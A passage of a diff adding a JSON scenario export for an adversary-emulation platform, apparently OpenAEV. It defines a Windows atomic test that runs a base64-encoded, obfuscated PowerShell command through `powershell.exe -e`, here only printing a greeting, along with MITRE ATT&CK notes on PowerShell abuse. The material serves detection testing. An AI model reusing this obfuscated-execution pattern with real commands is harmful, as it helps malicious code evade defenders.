expectation_description\":null,\"expectation_score\":100.0,\"expectation_expectation_group\":false,\"expectation_expiration_time\":21600,\"expectation_is_multi_selectable\":false},{\"multiSelectable\":false,\"expectation_type\":\"VULNERABILITY\",\"expectation_name\":\"Vulnerability\",\"expectation_description\":null,\"expectation_score\":100.0,\"expectation_expectation_group\":false,\"expectation_expiration_time\":21600,\"expectation_is_multi_selectable\":false}],\"type\":\"expectation\"},{\"key\":\"obfuscated_code\",\"label\":\"obfuscated_code\",\"mandatory\":true,\"readOnly\":false,\"mandatoryGroups\":null,\"mandatoryConditionFields\":null,\"mandatoryConditionValues\":null,\"visibleConditionFields\":null,\"visibleConditionValues\":null,\"linkedFields\":[],\"linkedValues\":[],\"defaultValue\":\"JgAgACgAZwBjAG0AIAAoACcAaQBlAHsAMAB9ACcAIAAtAGYAIAAnAHgAJwApACkAIAAoACIAVwByACIAKwAiAGkAdAAiACsAIgBlAC0ASAAiACsAIgBvAHMAdAAgACcASAAiACsAIgBlAGwAIgArACIAbABvACwAIABmAHIAIgArACIAbwBtACAAUAAiACsAIgBvAHcAIgArACIAZQByAFMAIgArACIAaAAiACsAIgBlAGwAbAAhACcAIgApAA==\",\"type\":\"text\"}],\"variables\":[{\"key\":\"user\",\"label\":\"User that will receive the injection\",\"type\":\"String\",\"cardinality\":\"1\",\"children\":[{\"key\":\"user.id\",\"label\":\"Id of the user in the platform\",\"type\":\"String\",\"cardinality\":\"1\",\"children\":[]},{\"key\":\"user.email\",\"label\":\"Email of the user\",\"type\":\"String\",\"cardinality\":\"1\",\"children\":[]},{\"key\":\"user.firstname\",\"label\":\"First name of the user\",\"type\":\"String\",\"cardinality\":\"1\",\"children\":[]},{\"key\":\"user.lastname\",\"label\":\"Last name of the user\",\"type\":\"String\",\"cardinality\":\"1\",\"children\":[]},{\"key\":\"user.lang\",\"label\":\"Language of the user\",\"type\":\"String\",\"cardinality\":\"1\",\"children\":[]}]},{\"key\":\"exercise\",\"label\":\"Exercise of the current injection\",\"type\":\"Object\",\"cardinality\":\"1\",\"children\":[{\"key\":\"exercise.id\",\"label\":\"Id of the exercise in the platform\",\"type\":\"String\",\"cardinality\":\"1\",\"children\":[]},{\"key\":\"exercise.name\",\"label\":\"Name of the exercise\",\"type\":\"String\",\"cardinality\":\"1\",\"children\":[]},{\"key\":\"exercise.description\",\"label\":\"Description of the exercise\",\"type\":\"String\",\"cardinality\":\"1\",\"children\":[]}]},{\"key\":\"teams\",\"label\":\"List of team names for the injection\",\"type\":\"String\",\"cardinality\":\"n\",\"children\":[]},{\"key\":\"player_uri\",\"label\":\"Player interface platform link\",\"type\":\"String\",\"cardinality\":\"1\",\"children\":[]},{\"key\":\"challenges_uri\",\"label\":\"Challenges interface platform link\",\"type\":\"String\",\"cardinality\":\"1\",\"children\":[]},{\"key\":\"scoreboard_uri\",\"label\":\"Scoreboard interface platform link\",\"type\":\"String\",\"cardinality\":\"1\",\"children\":[]},{\"key\":\"lessons_uri\",\"label\":\"Lessons learned interface platform link\",\"type\":\"String\",\"cardinality\":\"1\",\"children\":[]}],\"context\":{},\"atomicTesting\":true,\"contract_id\":\"7c77b80b-42c5-4c35-8191-9149fd2d0b5b\",\"contract_attack_patterns_external_ids\":[],\"is_atomic_testing\":true,\"needs_executor\":true,\"platforms\":[\"Windows\"],\"domains\":[{\"listened\":true,\"domain_id\":\"994a38b8-0a97-425c-81c4-ed0923494161\",\"domain_name\":\"Endpoint\",\"domain_color\":\"#389CFF\",\"domain_created_at\":\"2026-07-13T17:17:13.795716Z\",\"domain_updated_at\":\"2026-07-13T17:17:13.795716Z\"}]}",
+      "injector_contract_custom" : false,
+      "injector_contract_needs_executor" : true,
+      "injector_contract_platforms" : [ "Windows" ],
+      "injector_contract_tags" : [ "a2ab5716-fcd1-451a-bc6d-6e60f7156172", "321a5ff9-aaf1-4a69-9c74-ee62a279d346", "93dc0c45-8c3f-44ea-9feb-e68995e65324", "f5317249-c6d3-475c-8705-a85b82e5d05c" ],
+      "injector_contract_payload" : {
+        "listened" : true,
+        "payload_id" : "91236510-8887-4a1b-a030-21a34cae6296",
+        "payload_type" : "Command",
+        "payload_name" : "PowerShell Command Execution",
+        "payload_description" : "Use of obfuscated PowerShell to execute an arbitrary command; outputs \"Hello, from PowerShell!\". Example is from the 2021 Threat Detection Report by Red Canary.\n",
+        "payload_platforms" : [ "Windows" ],
+        "payload_cleanup_executor" : null,
+        "payload_cleanup_command" : null,
+        "payload_elevation_required" : false,
+        "payload_arguments" : [ {
+          "type" : "text",
+          "subtype" : null,
+          "key" : "obfuscated_code",
+          "default_value" : "JgAgACgAZwBjAG0AIAAoACcAaQBlAHsAMAB9ACcAIAAtAGYAIAAnAHgAJwApACkAIAAoACIAVwByACIAKwAiAGkAdAAiACsAIgBlAC0ASAAiACsAIgBvAHMAdAAgACcASAAiACsAIgBlAGwAIgArACIAbABvACwAIABmAHIAIgArACIAbwBtACAAUAAiACsAIgBvAHcAIgArACIAZQByAFMAIgArACIAaAAiACsAIgBlAGwAbAAhACcAIgApAA==",
+          "description" : null,
+          "separator" : null
+        } ],
+        "payload_prerequisites" : [ ],
+        "payload_external_id" : "a538de64-1c74-46ed-aa60-b995ed302598",
+        "payload_source" : "COMMUNITY",
+        "payload_expectations" : [ "PREVENTION", "DETECTION" ],
+        "payload_status" : "UNVERIFIED",
+        "payload_execution_arch" : "ALL_ARCHITECTURES",
+        "payload_collector_type" : "openaev_atomic_red_team",
+        "payload_detection_remediations" : [ ],
+        "payload_output_parsers" : [ ],
+        "payload_created_at" : "2026-07-14T03:14:07.122605Z",
+        "payload_updated_at" : "2026-07-14T03:14:07.122614Z",
+        "command_executor" : "cmd",
+        "command_content" : "powershell.exe -e  #{obfuscated_code}\n"
+      },
+      "injector_contract_created_at" : "2026-07-14T03:14:07.123587Z",
+      "injector_contract_updated_at" : "2026-07-15T07:52:38.342604Z",
+      "injector_contract_attack_patterns" : [ {
+        "attack_pattern_id" : "548ab803-e030-40ae-912e-74ef3e51636d",
+        "attack_pattern_name" : "PowerShell",
+        "attack_pattern_description" : "Adversaries may abuse PowerShell commands and scripts for execution. PowerShell is a powerful interactive command-line interface and scripting environment included in the Windows operating system.(Citation: TechNet PowerShell) Adversaries can use PowerShell to perform a number of actions, including discovery of information and execution of code. Examples include the <code>Start-Process</code> cmdlet which can be used to run an executable and the <code>Invoke-Command</code> cmdlet which runs a command locally or on a remote computer (though administrator permissions are required to use PowerShell to connect to remote systems).\n\nPowerShell may also be used to download and run executables from the Internet, which can be executed from disk or in memory without touching disk.\n\nA number of PowerShell-based offensive testing tools are available, including [Empire](https://attack.mitre.org/software/S0363),  [PowerSploit](https://attack.mitre.org/software/S0194), [PoshC2](https://attack.mitre.org/software/S0378), and PSAttack.(Citation: Github PSAttack)\n\nPowerShell commands/scripts can also be executed without directly invoking the <code>powershell.exe</code> binary through interfaces to PowerShell's underlying <code>System.Management.Automation</code> assembly DLL exposed through the .NET framework and Windows Common Language Interface (CLI).(Citation: Sixdub PowerPick Jan 2016)(Citation: SilentBreak Offensive PS Dec 2015)(Citation: Microsoft PSfromCsharp APR 2014)",
+        "attack_pattern_external_id" : "T1059.001",
+        "attack_pattern_kill_chain_phases" : [ {
+          "phase_id" : "5293c38f-0089-4667-b923-c75c155503a9",
+          "phase_external_id" : "TA0002",
+          "phase_stix_id" : "x-mitre-tactic--4ca45d45-df4d-4613-8980-bac22d278fa5",
+          "phase_name" : "Execution",
+          "phase_shortname" : "execution",
+          "phase_kill_chain_name" : "mitre-attack",
+          "phase_description" : "The adversary is trying to run malicious code.\n\nExecution consists of techniques that result in adversary-controlled code running on a local or remote system. Techniques that run malicious code are often paired with techniques from all other tactics to achieve broader goals, like exploring a network or stealing data. For example, an adversary might use a remote access tool to run a PowerShell script that does Remote System Discovery. ",
+          "phase_order" : 3
+        } ]
+      } ],
+      "injector_contract_domains" : [ "994a38b8-0a97-425c-81c4-ed0923494161" ],
+      "injector_contract_vulnerabilities" : [ ],
+      "injector_contract_atomic_testing" : true,
+      "injector_contract_import_available" : false,
+      "injector_contract_id" : "7c77b80b-42c5-4c35-8191-9149fd2d0b5b",
+      "injector_contract_arch" : "ALL_ARCHITECTURES",
+      "injector_contract_injector_type" : "openaev_implant",
+      "injector_contract_payload_status" : "UNVERIFIED",
+      "injector_contract_injectors" : [ "49229430-b5b5-431f-ba5b-f36f599b0144" ],
+      "injector_contract_injector_names" : {
+        "49229430-b5b5-431f-ba5b-f36f599b0144" : "OpenAEV Implant"
+      }
+    },
+    "inject_tags" : [ ],
+    "inject_teams" : [ ],
+    "inject_documents" : [ ]
+  } ],
+  "scenario_tags" : [ {
+    "tag_id" : "47df5168-71a2-4a5a-b51e-58174c634626",
+    "tag_name" : "technique:t1685.005",
+    "tag_color" : "#3b82f6"
+  }, {
+    "tag_id" : "3f688b6c-d922-4dc5-b2e1-659fbceb4087",
+    "tag_name" : "technique:t1547.001",
+    "tag_color" : "#3b82f6"
+  }, {
+    "tag_id" : "99dc8f62-a270-4948-8a74-93d30afe35ca",
+    "tag_name" : "technique:t1053.005",
+    "tag_color" : "#3b82f6"
+  }, {
+    "tag_id" : "f5317249-c6d3-475c-8705-a85b82e5d05c",
+    "tag_name" : "technique:t1059.001",
+    "tag_color" : "#3b82f6"
+  }, {
+    "tag_id" : "92742bbd-2566-420b-815d-c387e56b1eea",
+    "tag_name" : "technique:t1078.003",
+    "tag_color" : "#3b82f6"
+  }, {
+    "tag_id" : "f61acdd9-71f5-47b3-a3a0-081e4d9bcc93",
+    "tag_name" : "technique:t1110.001",
+    "tag_color" : "#3b82f6"
+  }, {
+    "tag_id" : "a2ab5716-fcd1-451a-bc6d-6e60f7156172",
+    "tag_name" : "source:atomic-red-team",
+    "tag_color" : "#ef4444"
+  }, {
+    "tag_id" : "321a5ff9-aaf1-4a69-9c74-ee62a279d346",
+    "tag_name" : "platform:windows",
+    "tag_color" : "#10b981"
+  }, {
+    "tag_id" : "fd41eeac-4eb0-45ae-b8d1-f3a9c654863d",
+    "tag_name" : "executor:powershell",
+    "tag_color" : "#8b5cf6"
+  }, {
+    "tag_id" : "93dc0c45-8c3f-44ea-9feb-e68995e65324",
+    "tag_name" : "executor:command_prompt",
+    "tag_color" : "#8b5cf6"
+  } ],
+  "scenario_documents" : [ ],
+  "scenario_channels" : [ ],
+  "scenario_articles" : [ ],
+  "scenario_challenges" : [ ],
+  "scenario_lessons_categories" : [ ],
+  "scenario_lessons_questions" : [ ],
+  "scenario_variables" : [ ]
+}
